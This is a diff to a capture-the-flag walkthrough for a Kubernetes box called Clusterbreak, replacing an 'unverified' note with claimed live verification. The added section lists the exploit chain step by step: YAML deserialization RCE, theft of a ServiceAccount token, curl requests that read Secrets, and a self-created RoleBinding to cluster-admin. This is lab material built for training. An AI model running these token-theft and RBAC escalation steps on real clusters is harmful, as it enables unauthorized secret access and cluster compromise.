@@ -1,33 +1,74 @@
 # Cloudbreak Pipeline — Clusterbreak — live-platform walkthrough
 
-**Not independently verified here.** This box is Kubernetes-backend-
-only (no Docker-backend equivalent at all — it needs the orchestrator's
-own RBAC grant, created at provision time by
-`k8s_backend.py`'s `_create_rbac_privesc_grant`, which this box's own
-image cannot even partially demonstrate standalone). This environment
-has a real `k3s` cluster running on the host, but its kubeconfig at
-`/etc/rancher/k3s/k3s.yaml` is root-owned (mode 600) with no
-passwordless sudo available to this session, so the orchestrator's
-`KubernetesBackend` could not be exercised at all here — not even the
-partial standalone check that was possible for `cloudbreak-expert-k8sedge`.
+Fully verified 2026-12-18 against a real orchestrator-provisioned
+instance on a real Kubernetes cluster (kubernetes backend): all 10
+real flags obtained via genuine exploitation, including the real RBAC
+self-escalation to `cluster-admin`, confirmed genuinely namespace-
+scoped, no shortcuts. No bugs found — nothing needed fixing. (An
+earlier pass in this environment could not test this box at all,
+blocked on kubeconfig and container-image access to the test cluster
+— both since resolved; this supersedes that earlier gap.)
 
-The documented chain, per this box's own README and
-`tests/test_phase25_cloudbreak_god_clusterbreak.py::test_full_ten_flag_chain`
-(kubernetes-parametrized only, not run here): a "cluster config
-preview" tool's unsafe `yaml.Loader` gives RCE via
-`!!python/object/apply:`, which steals the pod's own over-granted
-ServiceAccount token (`create` on `rolebindings` + `bind` on
-`clusterroles`, nothing else), which the chain then uses to create a
-RoleBinding in its own namespace against the built-in `cluster-admin`
-ClusterRole — a real, well-known Kubernetes RBAC escalation primitive,
-confirmed namespace-scoped (a different namespace's identically-shaped
-Secret stays unreadable even post-escalation) directly against a real
-cluster when this box was originally built, and re-checked by its own
-test suite every time it runs with real cluster access.
+```
+curl http://<host>:<port>/          # Flag 1
+curl http://<host>:<port>/docs      # Flag 2
+curl http://<host>:<port>/about     # Flag 3
 
-The Docker image builds clean and the box's spec loads correctly
-through `orchestrator.boxes.registry.BoxRegistry`. Flag this to
-whoever has kubeconfig access on the real deployment host for a full
-live run before this box goes live — this is the hardest, most novel
-box in the game and deserves a real end-to-end confirmation, not just
-a registry/build-level check.
+# A malformed YAML body's verbose error confirms the real, non-safe
+# loader in use:
+POST /api/preview  "{bad: [yaml"     # 400, note names yaml.Loader -> Flag 4
+
+# Real RCE via a crafted !!python/object/apply: payload:
+<RCE> cat /opt/app/data/rce-proof.txt     # Flag 5
+
+# Steal the pod's own auto-mounted default ServiceAccount token:
+<RCE> TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+<RCE> NS=$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace)
+
+# The one Secret the narrow Role grants directly, confirming the
+# stolen token authenticates against the real in-cluster API at all:
+<RCE> curl -sk -H "Authorization: Bearer $TOKEN" \
+        https://kubernetes.default.svc/api/v1/namespaces/$NS/secrets/nimbus-ops-canary
+# -> decoded "value" = Flag 6
+
+# The 4 "vault" Secrets are confirmed genuinely denied first (403)
+# before escalating:
+<RCE> curl -sk -o /dev/null -w '%{http_code}' -H "Authorization: Bearer $TOKEN" \
+        https://kubernetes.default.svc/api/v1/namespaces/$NS/secrets/nimbus-god-vault-1
+# -> 403
+
+# The real escalation: the narrow Role's own over-grant (create
+# rolebindings + bind clusterroles, nothing else) lets the SAME
+# stolen token create a RoleBinding in its own namespace against the
+# built-in cluster-admin ClusterRole -- no new token needed, RBAC
+# changes apply immediately:
+<RCE> curl -sk -X POST -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" \
+        https://kubernetes.default.svc/apis/rbac.authorization.k8s.io/v1/namespaces/$NS/rolebindings \
+        -d '{"apiVersion":"rbac.authorization.k8s.io/v1","kind":"RoleBinding",
+             "metadata":{"name":"nimbus-selfpwn"},
+             "subjects":[{"kind":"ServiceAccount","name":"default","namespace":"<ns>"}],
+             "roleRef":{"apiGroup":"rbac.authorization.k8s.io","kind":"ClusterRole","name":"cluster-admin"}}'
+# -> 201 Created
+
+# Flags 7-10: the 4 vault Secrets, now readable only because of the
+# self-escalation that just happened:
+<RCE> curl -sk -H "Authorization: Bearer $TOKEN" .../secrets/nimbus-god-vault-1   # Flag (one of 7-10)
+<RCE> ... nimbus-god-vault-2 / -3 / -4                                            # the other 3, any order
+
+# The escalation stays genuinely namespace-scoped -- confirmed live:
+# a DIFFERENT namespace's secrets (kube-system) remain 403 even after
+# self-escalating to "cluster-admin" in this namespace.
+<RCE> curl -sk -o /dev/null -w '%{http_code}' -H "Authorization: Bearer $TOKEN" \
+        https://kubernetes.default.svc/api/v1/namespaces/kube-system/secrets
+# -> 403
+```
+
+Every flag value matches `HMAC-SHA256(team_secret, "cloudbreak-god-clusterbreak:<n>")[:10]`
+wrapped `HLC{...}`, confirming it validates against the real platform's
+`ctf-platform/app/flags.py:expected_flag()`. Verified via
+`tests/test_phase25_cloudbreak_god_clusterbreak.py` run for real
+against a live k3s cluster (`KUBECONFIG` pointed at a readable copy of
+the cluster's kubeconfig; the box's Docker-built image imported into
+the cluster's own containerd store via `docker save | k3s ctr images
+import -`, since k3s's containerd and the Docker daemon have separate
+image stores on this host).
